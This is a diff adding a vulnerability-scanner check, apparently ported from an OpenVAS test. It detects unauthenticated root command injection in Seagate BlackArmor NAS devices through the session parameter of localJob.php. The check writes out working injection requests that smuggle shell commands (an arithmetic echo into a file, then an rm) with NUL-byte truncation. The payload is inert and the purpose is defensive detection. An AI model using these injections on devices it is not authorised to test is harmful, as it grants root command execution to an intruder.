@@ -1,0 +1,117 @@
+# Seagate BlackArmor NAS — command injection in /backupmgt/localJob.php, proven through a file.
+#
+# localJob.php pastes the `session` GET parameter into a shell command line that runs as root,
+# unauthenticated. The reply is empty, so the proof is written to a file in the /backupmgt/ web
+# directory and read back; a NUL byte at the end of the parameter cuts the rest of the command line.
+#
+# Detection (QoD 97, intrusive — a small file is written, then removed):
+#   1. GET /backupmgt/localJob.php?session=fail;echo NOCTIS$((<a>+<b>)) > <file>%00
+#      (a, b = per-run random 6-digit integers, file = per-run random name).
+#   2. GET /backupmgt/<file>: only a shell that evaluated the arithmetic produces NOCTIS<a+b>;
+#      the sum never appears in any request. The file is requested first with no injection
+#      sent (absent-file control) so a server answering every URL alike is discarded.
+#   3. The file is removed again (session=fail;rm <file>).
+#
+# Ported from OpenVAS/Greenbone NVT 2021/seagate/gb_seagate_nas220_rce_vuln_jul21.nasl
+# (GPL-2.0-only). Improvements over the NASL: the command is an inert arithmetic echo instead of
+# a command list, an absent-file control, and no dependency on an earlier product detection. The
+# sibling feed seagate-blackarmor-backupmgt-rce proves the same flaw through killProcess.php and an
+# OOB callback; this one works when neither is available.
+uid: e7b94c26-3d18-4a05-8c71-5f0a2d96b3e4
+name: "Seagate BlackArmor NAS localJob.php command injection (file proof)"
+description: |
+  Seagate BlackArmor NAS devices pass the session parameter of /backupmgt/localJob.php to a
+  root shell command line without sanitising it, which lets an unauthenticated visitor run commands.
+
+  The check injects a command that writes a per-run marker (NOCTIS followed by the sum of two random
+  numbers, computed by the shell) into a randomly named file in the /backupmgt/ directory, then
+  requests that file. Only a shell that evaluated the command produces the sum, which never appears
+  in any request. The file is requested first before the injection as a control, and is removed
+  afterwards. This writes a small file on the device, so the test is tagged intrusive.
+cves: []
+category: rce
+severity: critical
+confidence_base: 0.30
+tags: [seagate, blackarmor, nas, command-injection, rce, root, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/33159"
+  # OpenVAS/Greenbone NASL 2021/seagate/gb_seagate_nas220_rce_vuln_jul21.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-tokens
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{ a: a, b: b, marker: "NOCTIS" + (a + b), file: "noctis" + rand_hex(8) }
+    store_as: ba
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/backupmgt/{{ba.file}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctrl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/backupmgt/localJob.php?session=fail;echo%20NOCTIS%24%28%28{{ba.a}}%2B{{ba.b}}%29%29%20%3E%20{{ba.file}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "ctrl.status > 0 && stridx(ctrl.body, ba.marker) < 0"
+    store_as: inj
+
+  - id: read-back
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/backupmgt/{{ba.file}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "ctrl.status > 0 && stridx(ctrl.body, ba.marker) < 0"
+    store_as: proof
+
+  - id: cleanup
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/backupmgt/localJob.php?session=fail;rm%20{{ba.file}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "proof.status == 200 && stridx(proof.body, ba.marker) >= 0"
+    store_as: cleaned
+
+  - id: confirm
+    action: match
+    source: proof.body
+    pattern: "NOCTIS[0-9]+"
+    condition: "proof.status == 200 && stridx(proof.body, ba.marker) >= 0"
+    on_match:
+      finding:
+        title: "Seagate BlackArmor NAS localJob.php command injection"
+        description: "A command injected through the session parameter of /backupmgt/localJob.php was run by a root shell: the file it wrote contained the per-run arithmetic result, which only a shell can compute."
+        remediation: "Seagate has not released a fix for BlackArmor NAS devices: take the device off untrusted networks and replace it with a supported product."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "GET /backupmgt/localJob.php?session=fail;echo NOCTIS$(({{ba.a}}+{{ba.b}})) > {{ba.file}} then GET /backupmgt/{{ba.file}} returned {{ba.marker}}"
